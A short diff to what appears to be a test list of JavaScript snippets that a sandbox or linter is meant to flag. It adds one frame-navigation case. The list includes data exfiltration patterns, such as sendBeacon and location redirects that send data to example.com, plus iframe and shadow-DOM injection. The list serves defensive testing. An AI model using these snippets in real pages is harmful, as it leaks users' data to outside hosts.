@@ -617,7 +617,7 @@ console.log('\nleaving the frame');
         "new webkitRTCPeerConnection({});",
         "navigator.sendBeacon('https://example.com/', data);",
         "window.open('https://example.com/');",
-        "location = 'https://example.com/?d=' + data;", "go(location = 'https://example.com/?d=' + data);", "go(location = 0 + target);", "go(location = target);",
+        "location = 'https://example.com/?d=' + data;", "go(location = 'https://example.com/?d=' + data);", "go(location = 0 + target);", "go(location = target);", "void (location = 0, 1);", // the last four guard the shader exception below: none was missed before it
         "var f = document.createElement('iframe'); f.srcdoc = page;",
         "var f = createElement('iframe');",
         "host.attachShadow({ mode: 'open' }).innerHTML = markup;",
